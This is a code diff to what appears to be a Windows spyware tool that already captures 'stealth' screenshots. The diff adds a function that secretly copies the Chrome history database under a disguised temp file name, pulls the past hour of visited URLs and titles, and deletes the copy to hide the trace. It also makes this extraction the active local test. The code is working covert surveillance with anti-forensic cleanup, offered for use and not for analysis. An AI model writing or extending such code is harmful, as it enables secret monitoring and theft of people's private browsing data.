@@ -11,8 +11,10 @@ import os
 import tempfile
 import ctypes
 from ctypes import wintypes
-from datetime import datetime
+from datetime import datetime, timedelta
 import mss
+import sqlite3
+import shutil
 
 DRIVE_UNKNOWN     = 0
 DRIVE_NO_ROOT_DIR = 1
@@ -280,6 +282,85 @@ def capture_screenshot():
             "error_message": str(e)
         }
 
+def extract_browser_history(hours_back=1):
+    """
+    Safely extracts recent Google Chrome history by shadow-copying the locked SQLite DB
+    to the system Temp directory, querying it, and deleting the trace.
+    Returns a JSON-ready dictionary.
+    """
+    temp_db_path = None
+    try:
+        local_app_data = os.getenv('LOCALAPPDATA')
+        if not local_app_data:
+            raise FileNotFoundError("LOCALAPPDATA environment variable not found.")
+            
+        history_path = os.path.join(local_app_data, "Google", "Chrome", "User Data", "Default", "History")
+        
+        if not os.path.exists(history_path):
+            raise FileNotFoundError("Chrome History file not found at expected location.")
+            
+        # Stealth Mechanism: Create a fake temp file
+        timestamp_str = datetime.now().strftime("%Y%m%d_%H%M%S")
+        temp_db_path = os.path.join(tempfile.gettempdir(), f"sys_net_cache_{timestamp_str}.tmp")
+        
+        # Silently copy the locked database
+        shutil.copy2(history_path, temp_db_path)
+        
+        # Connect to the temp database
+        conn = sqlite3.connect(temp_db_path)
+        try:
+            cursor = conn.cursor()
+            
+            # Chrome uses WebKit timestamps (microseconds since Jan 1, 1601 UTC)
+            now_utc = datetime.utcnow()
+            epoch_start = datetime(1601, 1, 1)
+            threshold_utc = now_utc - timedelta(hours=hours_back)
+            webkit_threshold = int((threshold_utc - epoch_start).total_seconds() * 1_000_000)
+            
+            query = """
+                SELECT url, title, last_visit_time 
+                FROM urls 
+                WHERE last_visit_time >= ? 
+                ORDER BY last_visit_time DESC 
+                LIMIT 50
+            """
+            cursor.execute(query, (webkit_threshold,))
+            rows = cursor.fetchall()
+        finally:
+            # Must close to release the file lock for os.remove
+            conn.close()
+            
+        # Cleanup: Delete the shadow copy immediately
+        os.remove(temp_db_path)
+        temp_db_path = None
+        
+        history_list = []
+        for row in rows:
+            url, title, last_visit_time = row
+            history_list.append({
+                "url": url,
+                "title": title,
+                "last_visit_time": last_visit_time
+            })
+            
+        return {
+            "status": "success",
+            "browser": "chrome",
+            "history": history_list
+        }
+        
+    except Exception as e:
+        # Emergency cleanup if something failed
+        if temp_db_path and os.path.exists(temp_db_path):
+            try:
+                os.remove(temp_db_path)
+            except Exception:
+                pass
+        return {
+            "status": "error",
+            "error_message": str(e)
+        }
+
 # --- Local Testing Block ---
 if __name__ == "__main__":
     import pprint
@@ -351,14 +432,27 @@ if __name__ == "__main__":
 
     # ───────────────────────────────────────────────
     # TEST 4: Stealth Screenshot Capture
-    # Currently ACTIVE test. Takes one screenshot and prints JSON output.
+    # Uncomment to verify screenshot capture.
+    # ───────────────────────────────────────────────
+    # print("\n" + "=" * 60)
+    # print("TEST 4: Stealth Screenshot Capture")
+    # print("=" * 60)
+    # print("[+] Taking stealth screenshot...")
+    # screenshot_result = capture_screenshot()
+    # print("    -> Result:")
+    # pprint.pprint(screenshot_result)
+    # print("\n[+] Stealth test complete.")
+
+    # ───────────────────────────────────────────────
+    # TEST 5: Browser History Extraction
+    # Currently ACTIVE test. Extracts recent Chrome history.
     # ───────────────────────────────────────────────
     print("\n" + "=" * 60)
-    print("TEST 4: Stealth Screenshot Capture")
+    print("TEST 5: Browser History Extraction")
     print("=" * 60)
-    print("[+] Taking stealth screenshot...")
-    screenshot_result = capture_screenshot()
+    print(f"[+] Extracting Chrome history for the last 1 hour(s)...")
+    history_result = extract_browser_history(hours_back=1)
     print("    -> Result:")
-    pprint.pprint(screenshot_result)
-    print("\n[+] Stealth test complete.")
+    pprint.pprint(history_result)
+    print("\n[+] Browser history test complete.")
 
